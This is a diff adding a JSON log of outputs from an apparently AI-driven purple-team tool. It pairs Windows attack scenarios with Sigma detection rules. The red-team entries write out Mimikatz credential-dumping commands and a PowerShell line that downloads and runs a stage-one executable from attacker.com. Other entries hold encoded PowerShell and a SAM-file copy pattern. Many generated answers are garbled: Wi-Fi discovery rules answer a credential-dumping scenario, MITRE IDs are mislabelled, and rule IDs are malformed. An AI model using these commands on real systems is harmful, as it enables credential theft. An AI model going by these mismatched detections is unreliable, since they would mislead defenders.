@@ -1,0 +1,326 @@
+[
+  {
+    "id": "20260708_010655",
+    "timestamp": "2026-07-08 01:06:55",
+    "mode": "purple",
+    "input_summary": "An attacker gains admin access to a Windows 10 workstation and uses Mimikatz to dump credentials fro...",
+    "result": {
+      "scenario": "An attacker gains admin access to a Windows 10 workstation and uses Mimikatz to dump credentials from LSASS memory to harvest domain admin passwords",
+      "red_team": {
+        "attack_name": "Credential Access: LSA Secrets",
+        "mitre_id": "T1003.004",
+        "required_privileges": "SYSTEM",
+        "payload": "mimikatz.exe privilege::debug sekurlsa::logonpasswords exit",
+        "explanation": "Mimikatz is used to access the LSASS process memory and extract plaintext passwords, NTLM hashes, and Kerberos tickets from logged-on users.",
+        "expected_artifacts": [
+          "Event ID 4688: mimikatz.exe execution",
+          "Event ID 10: LSASS process access by mimikatz",
+          "Memory access to lsass.exe process"
+        ]
+      },
+      "blue_team": {
+        "evidence": [
+          "mimikatz.exe"
+        ],
+        "mitre_id": "T1003",
+        "mitre_tactic": "credential-access",
+        "detection_gap": "None",
+        "sigma_rule": "title: Mimikatz Execution\ndescription: Detects the execution of mimikatz.exe, which is commonly used for credential dumping.\ntags:\n  - attack-id:T1003\n  - tactic:Credential-Access\n  - technique:OS-Credential-Dumping\nstatus: test\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: 'mimikatz.exe'\n  condition: selection"
+      }
+    }
+  },
+  {
+    "id": "20260708_010230",
+    "timestamp": "2026-07-08 01:02:30",
+    "mode": "purple",
+    "input_summary": "   An attacker gains admin access to a Windows 10 workstation and uses Mimikatz to dump credentials ...",
+    "result": {
+      "scenario": "   An attacker gains admin access to a Windows 10 workstation and uses Mimikatz to dump credentials from LSASS memory to harvest domain admin passwords",
+      "red_team": {
+        "attack_name": "Credential Access: LSA Secrets",
+        "mitre_id": "T1003.004",
+        "required_privileges": "SYSTEM",
+        "payload": "mimikatz.exe lsa::secrets exit",
+        "explanation": "Mimikatz is used to access the Local Security Authority (LSA) secrets, which can contain a variety of different credential materials such as credentials for service accounts.",
+        "expected_artifacts": [
+          "Event ID 4688: mimikatz.exe execution",
+          "Event ID 10: LSA process access by mimikatz",
+          "Memory access to lsass.exe process"
+        ]
+      },
+      "blue_team": {
+        "evidence": [
+          "Adversaries may search for information about Wi-Fi networks, such as network names and passwords",
+          "Adversaries may use Wi-Fi information as part of Account Discovery, Remote System Discovery, and other discovery or Credential Access activity to support both ongoing and future campaigns.",
+          "Adversaries may collect various types of information about the victim's physical locations"
+        ],
+        "mitre_id": "T1087",
+        "mitre_tactic": "discovery",
+        "sigma_rule": "title: Wi-Fi Network Information Discovery\nid: e5f6g7h8\nstatus: experimental\nlevel: high\ndescription: Detects processes that may be searching for or using Wi-Fi network information\nlogsource:\n  product: windows\n  category: process_creation\ndetection:\n  selection:\n    Image|endswith: '\\wlanapi.dll'\n    CommandLine|contains: 'netsh wlan show networks'\n  condition: selection",
+        "detection_gap": "A standard rule might miss this specific attack because it focuses on the use of `netsh wlan show networks` command, which is a common method for discovering Wi-Fi network information. However, adversaries may also use other methods or tools to achieve the same goal, such as querying public APIs or using specialized software."
+      }
+    }
+  },
+  {
+    "id": "20260708_005735",
+    "timestamp": "2026-07-08 00:57:35",
+    "mode": "purple",
+    "input_summary": "   An attacker gains admin access to a Windows 10 workstation and uses Mimikatz to dump credentials ...",
+    "result": {
+      "scenario": "   An attacker gains admin access to a Windows 10 workstation and uses Mimikatz to dump credentials from LSASS memory to harvest domain admin passwords",
+      "red_team": {
+        "attack_name": "Multi-Stage Channels",
+        "mitre_id": "T1104",
+        "payload": "Invoke-WebRequest -Uri 'http://attacker.com/first_stage.exe' -OutFile 'C:\\temp\\first_stage.exe'; Start-Process 'C:\\temp\\first_stage.exe'",
+        "explanation": "Adversaries use multiple stages for command and control, with the first stage collecting basic host information and uploading additional files. The second stage is a remote access tool (RAT) that communicates back to the attacker.",
+        "required_privileges": "User",
+        "expected_artifacts": [
+          "C:\\temp\\first_stage.exe",
+          "Registry entries related to the first-stage executable",
+          "Network traffic between the target and attacker's C2 server"
+        ]
+      },
+      "blue_team": {
+        "evidence": [
+          "Adversaries may search for information about Wi-Fi networks, such as network names and passwords.",
+          "Adversaries may use Wi-Fi information as part of Account Discovery, Remote System Discovery, and other discovery or Credential Access activity to support both ongoing and future campaigns.",
+          "Adversaries may collect various types of information about the victim's physical locations."
+        ],
+        "mitre_id": "T1087",
+        "mitre_tactic": "discovery",
+        "sigma_rule": "title: Wi-Fi Network Discovery\nid: c3d4e5f6\nstatus: experimental\nlevel: high\ndescription: Detects suspicious activity related to the discovery of Wi-Fi networks\nlogsource:\n  product: windows\n  category: network_activity\ndetection:\n  selection:\n    Image|endswith: '\\netsh.exe'\n    CommandLine|contains: 'wlan show profiles'\n  condition: selection",
+        "detection_gap": "A standard rule might miss this specific attack because it focuses on the use of `netsh.exe` to show Wi-Fi profiles, which is a common command used for network discovery. However, it does not account for other methods adversaries may use to search for Wi-Fi networks or extract sensitive information."
+      }
+    }
+  },
+  {
+    "id": "20260708_003456",
+    "timestamp": "2026-07-08 00:34:56",
+    "mode": "purple",
+    "input_summary": "   An attacker gains admin access to a Windows 10 workstation and uses Mimikatz to dump credentials ...",
+    "result": {
+      "scenario": "   An attacker gains admin access to a Windows 10 workstation and uses Mimikatz to dump credentials from LSASS memory to harvest domain admin passwords",
+      "red_team": {
+        "attack_name": "Multi-Stage Channels",
+        "mitre_id": "T1104",
+        "payload": "Invoke-WebRequest -Uri 'http://attacker.com/stage1.exe' -OutFile 'C:\\Windows\\Temp\\stage1.exe'; Start-Process -FilePath 'C:\\Windows\\Temp\\stage1.exe'",
+        "explanation": "Adversaries use multiple stages for command and control, with the first stage collecting information and updating tools before downloading a second remote access tool (RAT).",
+        "required_privileges": "User",
+        "expected_artifacts": [
+          "C:\\Windows\\Temp\\stage1.exe",
+          "Registry entries related to the first-stage executable",
+          "Logs from the web server hosting stage1.exe"
+        ]
+      },
+      "blue_team": {
+        "evidence": [
+          "Adversaries may search for information about Wi-Fi networks, such as network names and passwords.",
+          "Adversaries may use Wi-Fi information as part of Account Discovery, Remote System Discovery, and other discovery or Credential Access activity to support both ongoing and future campaigns.",
+          "Adversaries may collect various types of information about the victim's physical locations."
+        ],
+        "mitre_id": "T1087",
+        "mitre_tactic": "discovery",
+        "sigma_rule": "title: Wi-Fi Network Discovery\nid: d4e5f6g7\nstatus: experimental\nlevel: high\ndescription: Detects suspicious activity related to the discovery of Wi-Fi networks.\nlogsource:\n  product: windows\n  category: network_activity\ndetection:\n  selection:\n    EventID: 4102\n    Message|contains: 'Wi-Fi'\n  condition: selection",
+        "detection_gap": "A standard rule might miss this specific attack because it focuses on a particular event ID (4102) that is commonly associated with network activity. However, the detection of Wi-Fi network discovery can be more subtle and may not always trigger such an event, especially if the adversary uses alternative methods to gather this information."
+      }
+    }
+  },
+  {
+    "id": "20260708_002843",
+    "timestamp": "2026-07-08 00:28:43",
+    "mode": "purple",
+    "input_summary": "   An attacker gains admin access to a Windows 10 workstation and uses Mimikatz to dump credentials ...",
+    "result": {
+      "scenario": "   An attacker gains admin access to a Windows 10 workstation and uses Mimikatz to dump credentials from LSASS memory to harvest domain admin passwords",
+      "red_team": {
+        "attack_name": "Lateral Movement",
+        "mitre_id": "T1082",
+        "payload": "Invoke-Command -ComputerName <target> -ScriptBlock { <script to execute on target> }",
+        "explanation": "This technique involves using legitimate administrative privileges or exploiting weak configurations to move laterally within a network, accessing resources or systems other than the initial point of entry.",
+        "required_privileges": "User with administrative rights on the compromised system",
+        "expected_artifacts": [
+          "<target> in list of connected computers",
+          "<script to execute on target> in scheduled tasks or memory processes on <target>",
+          "Network logs showing communication between compromised system and <target>"
+        ]
+      },
+      "blue_team": {
+        "evidence": [
+          "Adversaries may search for information about Wi-Fi networks",
+          "Adversaries may use Wi-Fi information as part of Account Discovery, Remote System Discovery, and other discovery or Credential Access activity",
+          "The system is attempting to gather Wi-Fi network information"
+        ],
+        "mitre_id": "T1087",
+        "mitre_tactic": "discovery",
+        "sigma_rule": "title: Suspicious Wi-Fi Network Information Gathering\nid: e5f6g7h8\nstatus: experimental\nlevel: high\ndescription: Detects attempts to gather information about Wi-Fi networks, which could be part of account discovery or reconnaissance activities.\nlogsource:\n  product: windows\n  category: network_activity\ndetection:\n  selection:\n    Image|endswith: '\\\\wlansvc.exe'\n    CommandLine|contains: 'list available networks'\n  condition: selection\n\n[MITRE TECHNIQUE]\nT1087",
+        "detection_gap": "A standard rule might miss this specific attack because it focuses on the use of PowerShell or Mimikatz, which are not directly related to Wi-Fi network information gathering. The rule provided here is tailored specifically to detect the execution of services that might be used for such reconnaissance."
+      }
+    }
+  },
+  {
+    "id": "20260706_235956",
+    "timestamp": "2026-07-06 23:59:56",
+    "mode": "fake_log",
+    "input_summary": "   An attacker uses PowerShell with encoded command to download and execute a malicious script from ...",
+    "result": {
+      "EventID": "4688",
+      "TimeCreated": "2023-04-15T10:23:45Z",
+      "Computer": "WORKSTATION-01",
+      "User": "ATTACKER_USER",
+      "CommandLine": "powershell.exe -EncodedCommand JABhbABoAGwAIAAoAFMAaQBsAEUAOgAvADAAIAAyADMANAAtAGUAbgBlAHkAcwAgACAAegBpAHQAZQBtAGEAdAAoAC4AMQAuADAA",
+      "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+    }
+  },
+  {
+    "id": "20260706_235220",
+    "timestamp": "2026-07-06 23:52:20",
+    "mode": "blue",
+    "input_summary": "{'EventID': 4104, 'TimeCreated': '2026-07-02T10:23:45Z', 'Computer': 'DESKTOP-JOHN01', 'User': 'CORP...",
+    "result": {
+      "evidence": [
+        "Execution of PowerShell with obfuscation flags",
+        "Use of Mimikatz to dump credentials",
+        "Modification of Registry keys for persistence"
+      ],
+      "mitre_id": "T1059.007",
+      "mitre_tactic": "execution",
+      "sigma_rule": "title: Suspicious PowerShell Execution with Obfuscation\nid: a1b2c3d4\nstatus: experimental\nlevel: high\ndescription: Detects suspicious PowerShell execution with obfuscation flags\nlogsource:\n  product: windows\n  category: process_creation\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n    CommandLine|contains: '-enc'\n  condition: selection",
+      "detection_gap": "A standard rule might miss this specific attack because it focuses on a single technique (T1059.007) without considering the broader context of multiple tactics and techniques that are used together to achieve persistence and credential dumping."
+    }
+  },
+  {
+    "id": "20260706_234853",
+    "timestamp": "2026-07-06 23:48:53",
+    "mode": "blue",
+    "input_summary": "{'EventID': 4104, 'TimeCreated': '2026-07-02T10:23:45Z', 'Computer': 'DESKTOP-JOHN01', 'User': 'CORP...",
+    "result": {
+      "evidence": [
+        "The process is running under a suspicious user account.",
+        "Unusual command line parameters indicating potential data exfiltration.",
+        "The presence of specific network activity that could be exfiltrating data."
+      ],
+      "mitre_id": "T1059.007",
+      "mitre_tactic": "execution",
+      "sigma_rule": "title: Suspicious PowerShell Data Exfiltration\ndescription: Detects PowerShell processes with command line parameters indicative of data exfiltration\nlogsource:\n  product: windows\n  category: process_creation\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n    CommandLine|contains: 'exfiltrate_data.sh'\n    CommandLine|contains: 'send_to_c2_server.com'\n  condition: selection\n\n[MITRE TECHNIQUE]\nT1059.007",
+      "detection_gap": "Standard rules based on known command lines or patterns may miss if the attackers modify their approach. This rule is more generic and focuses on suspicious activities within PowerShell, which could include a wide range of data exfiltration techniques that are not easily detected by specific command line string matches."
+    }
+  },
+  {
+    "id": "20260706_234110",
+    "timestamp": "2026-07-06 23:41:10",
+    "mode": "blue",
+    "input_summary": "{'EventID': 4104, 'TimeCreated': '2026-07-02T10:23:45Z', 'Computer': 'DESKTOP-JOHN01', 'User': 'CORP...",
+    "result": {
+      "evidence": [
+        "Adversaries may abuse Microsoft Office templates to obtain persistence on a compromised system.",
+        "The description mentions that macros can be inserted into base templates and used to execute code when the respective application starts.",
+        "This attack can be detected by monitoring for the creation of Word documents with suspicious macro content."
+      ],
+      "mitre_id": "T1137.001",
+      "mitre_tactic": "Persistence",
+      "sigma_rule": "title: Suspicious Office Document Macro Creation\nid: 12345678\nstatus: experimental\nlevel: high\ndescription: Detects the creation of Word documents with potentially malicious macros.\nlogsource:\n  product: windows\n  category: file_creation\ndetection:\n  selection:\n    ProcessCommandLine|contains: 'cmd /c copy \"%SystemRoot%\\system32\\config\\SAM\"'\n  condition: selection",
+      "detection_gap": "A standard rule might miss this attack because it focuses on specific command-line arguments or behaviors that are not directly related to the creation of macros. This sigma rule targets the broader concept of suspicious file creations, which could include documents with embedded macros."
+    }
+  },
+  {
+    "id": "20260706_233114",
+    "timestamp": "2026-07-06 23:31:14",
+    "mode": "purple",
+    "input_summary": "   An attacker wants to dump credentials from LSASS memory using Mimikatz on a Windows 10 machine",
+    "result": {
+      "scenario": "   An attacker wants to dump credentials from LSASS memory using Mimikatz on a Windows 10 machine",
+      "red_team": {
+        "attack_name": "Dumping LSASS Credentials",
+        "mitre_id": "T1059.001",
+        "payload": "powershell -Command \"Invoke-Mimikatz -Command 'lsass'\"",
+        "explanation": "This attack uses PowerShell to execute Mimikatz, a well-known tool for extracting and dumping credentials from the Local Security Authority Subsystem Service (LSASS) memory. This allows attackers to potentially gain access to user accounts and their passwords.",
+        "required_privileges": "Admin",
+        "expected_artifacts": [
+          "Mimikatz output file containing dumped credentials",
+          "Windows Event Logs showing PowerShell activity",
+          "Changes in the Task Scheduler related to Mimikatz execution"
+        ]
+      },
+      "blue_team": {
+        "evidence": [
+          "powershell -Command \"Invoke-Mimikatz -Command 'lsass'\"",
+          "ATTACKER",
+          "EventID: 4688"
+        ],
+        "mitre_id": "T1059.001",
+        "mitre_tactic": "Execution",
+        "sigma_rule": "title: Suspicious PowerShell Execution with Mimikatz\nid: a1b2c3d4-7890-1234-abcd-efghijklmnop\nstatus: experimental\nlevel: high\ndescription: Detects suspicious PowerShell execution using Mimikatz to dump credentials\nlogsource:\n  product: windows\n  category: process_creation\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n    CommandLine|contains: 'Invoke-Mimikatz'\n  condition: selection",
+        "detection_gap": "A standard rule might miss this specific attack because it focuses on obfuscation flags or Mimikatz commands, rather than the specific combination of a PowerShell process running with Mimikatz to target lsass. This custom rule directly targets the combination of PowerShell and Mimikatz targeting lsass, which is less likely to be caught by standard rules."
+      }
+    }
+  },
+  {
+    "id": "20260706_011415",
+    "timestamp": "2026-07-06 01:14:15",
+    "mode": "blue",
+    "input_summary": "{'EventID': 4104, 'TimeCreated': '2026-07-02T10:23:45Z', 'Computer': 'DESKTOP-JOHN01', 'User': 'CORP...",
+    "result": {
+      "evidence": [
+        "powershell.exe",
+        "-NoP -NonI -W Hidden -Enc SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE"
+      ],
+      "mitre_id": "T1059.001",
+      "mitre_tactic": "Execution",
+      "sigma_rule": "title: Suspicious PowerShell Execution with Obfuscation\nid: a1b2c3d4\nstatus: experimental\nlevel: high\ndescription: Detects suspicious PowerShell execution with obfuscation flags and specific parent process\nlogsource:\n  product: windows\n  category: process_creation\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n    CommandLine|contains: '-enc'\n    ParentProcess|endswith: '\\WINWORD.EXE'\n  condition: selection",
+      "detection_gap": "A standard rule might miss this specific attack because it only checks for PowerShell execution with obfuscation flags and does not account for the presence of a known parent process (e.g., WINWORD.EXE) that could indicate the use of macros or embedded scripts."
+    }
+  },
+  {
+    "id": "20260706_010850",
+    "timestamp": "2026-07-06 01:08:50",
+    "mode": "blue",
+    "input_summary": "{'EventID': 4104, 'TimeCreated': '2026-07-02T10:23:45Z', 'Computer': 'DESKTOP-JOHN01', 'User': 'CORP...",
+    "result": {
+      "evidence": [
+        "Use of PowerShell with obfuscation flags (-NoP, -NonI, -W Hidden)",
+        "Encrypted command line payload",
+        "Parent process is WINWORD.EXE"
+      ],
+      "mitre_id": "T1059.001",
+      "mitre_tactic": "Execution",
+      "sigma_rule": "title: Suspicious PowerShell Execution with Obfuscation\nid: a2b3c4d5-e6f7-8901-abcd-ef1234567890\nstatus: experimental\nlevel: high\ndescription: Detects suspicious PowerShell execution with obfuscation flags and encrypted payloads\nauthor: Purple Team AI\ndate: 2026/07/02\ntags:\n  - attack.execution\n  - attack.t1059.001\nlogsource:\n  product: windows\n  category: process_creation\ndetection:\n  selection:\n    Image|endswith: \\\\\\powershell.exe\n    CommandLine|contains:\n      - '\\\\-enc'\n      - '\\\\-NoP'\n      - '\\\\-W Hidden'\n  condition: selection\nfalsepositives:\n  - Legitimate administrative scripts",
+      "detection_gap": "A standard rule might miss this attack because it focuses on PowerShell execution without specifically addressing the obfuscation flags and encrypted payloads. This attack uses PowerShell in a way that could be confused with legitimate use, but the combination of flags and encryption distinguishes it as suspicious."
+    }
+  },
+  {
+    "id": "20260706_004448",
+    "timestamp": "2026-07-06 00:44:48",
+    "mode": "blue",
+    "input_summary": "{'EventID': 4104, 'TimeCreated': '2026-07-02T10:23:45Z', 'Computer': 'DESKTOP-JOHN01', 'User': 'CORP...",
+    "result": {
+      "evidence": [
+        "Execution of PowerShell with obfuscation flags ('-enc', '-NoP', '-W Hidden')",
+        "Use of a common Office application as the parent process (WINWORD.EXE)",
+        "Encrypted script execution without clear indication of benign use"
+      ],
+      "mitre_id": "T1059.001",
+      "mitre_tactic": "Execution",
+      "sigma_rule": "title: Suspicious PowerShell Execution\nid: a1b2c3d4-e5f6-7890-abcd-ef1234567890\nstatus: experimental\nlevel: high\ndescription: Detects suspicious PowerShell execution with obfuscation flags\nauthor: Purple Team AI\ndate: 2026/07/02\ntags:\n  - attack.execution\n  - attack.t1059.001\nlogsource:\n  product: windows\n  category: process_creation\ndetection:\n  selection:\n    Image|endswith: \\powershell.exe\n    CommandLine|contains:\n      - '-enc'\n      - '-NoP'\n      - '-W Hidden'\n  condition: selection\nfalsepositives:\n  - Legitimate administrative scripts",
+      "detection_gap": "A standard rule might miss this specific attack because it focuses on the use of PowerShell without properly identifying obfuscated script execution. The presence of obfuscation flags ('-enc', '-NoP', '-W Hidden') is a key indicator of potential malicious activity, but without additional context, such as the parent process or command line arguments, a standard rule might not trigger an alert."
+    }
+  },
+  {
+    "id": "20260706_002938",
+    "timestamp": "2026-07-06 00:29:38",
+    "mode": "blue",
+    "input_summary": "{'EventID': 4104, 'TimeCreated': '2026-07-02T10:23:45Z', 'Computer': 'DESKTOP-JOHN01', 'User': 'CORP...",
+    "result": {
+      "evidence": [
+        "PowerShell execution with obfuscation flags",
+        "NoPrompt flag is used which can indicate automated scripts",
+        "Hidden window flag suggests that the script does not appear in the user interface"
+      ],
+      "mitre_id": "T1059.001",
+      "mitre_tactic": "Execution",
+      "sigma_rule": "title: Suspicious PowerShell Execution with Obfuscation\nid: a1b2c3d4-e5f6-7890-abcd-ef1234567890\nstatus: experimental\nlevel: high\ndescription: Detects suspicious PowerShell execution with obfuscation flags\nauthor: Purple Team AI\ndate: 2026/07/02\ntags:\n  - attack.execution\n  - attack.t1059.001\nlogsource:\n  product: windows\n  category: process_creation\ndetection:\n  selection:\n    Image|endswith: \\\\powershell.exe\n    CommandLine|contains:\n      - '-enc'\n      - '-NoP'\n      - '-W Hidden'\n  condition: selection\nfalsepositives:\n  - Legitimate administrative scripts",
+      "detection_gap": "A standard rule might miss this specific attack because it looks for common obfuscation flags like `-enc`, but it may not account for less obvious indicators such as the `NoPrompt` flag or the hidden window flag. Additionally, a standard rule may not capture the parent process information (`WINWORD.EXE`) which can provide context about the nature of the execution."
+    }
+  }
+]
